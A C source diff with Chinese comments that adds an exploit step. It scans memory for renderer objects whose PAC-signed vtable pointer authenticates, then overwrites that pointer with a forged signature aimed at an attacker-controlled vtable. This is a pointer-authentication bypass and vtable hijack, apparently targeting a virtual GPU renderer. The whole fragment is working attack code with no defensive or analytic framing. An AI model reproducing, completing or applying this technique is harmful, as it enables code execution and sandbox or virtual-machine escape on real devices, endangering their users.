@@ -145,6 +145,23 @@ static int vfl_check_device(uintptr_t ref, void *ctxp) {
     return 1;
 }
 
+struct vfl_vptr_ctx { uintptr_t vt; int replaced; };
+
+/* 找到带有效 ptrauth 签名的 renderer vptr 就地把 vptr 换成我们的 vtable。 */
+static int vfl_check_vptr(uintptr_t addr, void *ctxp) {
+    struct vfl_vptr_ctx *ctx = (struct vfl_vptr_ctx *)ctxp;
+    uint64_t stored = *(volatile uint64_t *)addr;
+    uintptr_t modifier = addr | ((uintptr_t)VFL_VGPU_VPTR_DIVERSITY << 48);
+    void *authed = ptrauth_auth_data((void *)(uintptr_t)stored, ptrauth_key_asda, modifier);
+    if ((uintptr_t)authed != ctx->vt) return 0;   /* 签名不对：不是真的 renderer 对象 */
+    uint64_t signed_ours = (uint64_t)(uintptr_t)ptrauth_sign_unauthenticated(
+        (void *)g_vtable, ptrauth_key_asda, modifier);
+    *(volatile uint64_t *)addr = signed_ours;
+    vlog("REPLACED renderer vptr @ %p -> %p", (void *)addr, (void *)g_vtable);
+    ctx->replaced = 1;
+    return 1;
+}
+
 struct vfl_renderer_ctx { uintptr_t vt; uintptr_t obj; };
 static int vfl_check_renderer(uintptr_t addr, void *ctxp) {
     struct vfl_renderer_ctx *ctx = (struct vfl_renderer_ctx *)ctxp;
@@ -183,6 +200,14 @@ static void *vfl_vgpu3d_thread(void *arg) {
          (void *)renderer_vt, (void *)device_vt);
     vfl_build_vtable(base);
     for (int tries = 0; tries < 1500 && !g_done; tries++) {
+        /* 直接改 renderer 对象的 vptr：找到值低 48 位等于 renderer vtable 的 8 字节，
+         * 用 ptrauth 验签（diversity 0x0FA1，modifier = 对象地址）确认它确实是
+         * 带签名的 vptr，再换成我们 vtable 的签名指针。 */
+        struct vfl_vptr_ctx { uintptr_t vt; int replaced; } vc = { renderer_vt, 0 };
+        if (vfl_scan_each(renderer_vt, vfl_check_vptr, &vc) && vc.replaced) {
+            g_done = 1;
+            break;
+        }
         struct vfl_dev_direct_ctx ddc = { renderer_vt, 0 };
         if (vfl_scan_each(device_vt, vfl_check_device_direct, &ddc) && ddc.device != 0) {
             vlog("device (by vtable) @ %p", (void *)ddc.device);
